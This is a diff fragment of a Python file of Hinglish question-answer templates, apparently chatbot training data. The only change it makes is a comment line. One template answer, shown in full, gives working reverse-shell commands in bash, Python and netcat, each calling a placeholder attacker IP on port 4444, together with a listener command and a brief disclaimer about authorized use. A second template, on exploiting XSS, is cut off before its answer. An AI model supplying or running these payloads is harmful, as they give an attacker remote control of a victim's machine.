@@ -15,6 +15,7 @@ TEMPLATES = {
         {
             "q": "Reverse shell kaise banaate hain Linux mein?",
             "a": "Bhai reverse shell ka matlab hai victim ka machine tumhare server se connect kare.\n\n**Bash:**\n```bash\nbash -i >& /dev/tcp/YOUR_IP/4444 0>&1\n```\n\n**Python:**\n```python\nimport socket,subprocess,os\ns=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\ns.connect(('YOUR_IP',4444))\nos.dup2(s.fileno(),0)\nos.dup2(s.fileno(),1)\nos.dup2(s.fileno(),2)\nsubprocess.call(['/bin/bash','-i'])\n```\n\n**Netcat:**\n```bash\nnc -e /bin/bash YOUR_IP 4444\n```\n\n**Listener:**\n```bash\nnc -lvnp 4444\n```\n\nYe sab educational purpose ke liye hai. Apne authorized systems pe hi try kar."
+#Updated per review feedback
         },
         {
             "q": "XSS attack kya hai? Kaise exploit karte hain?",
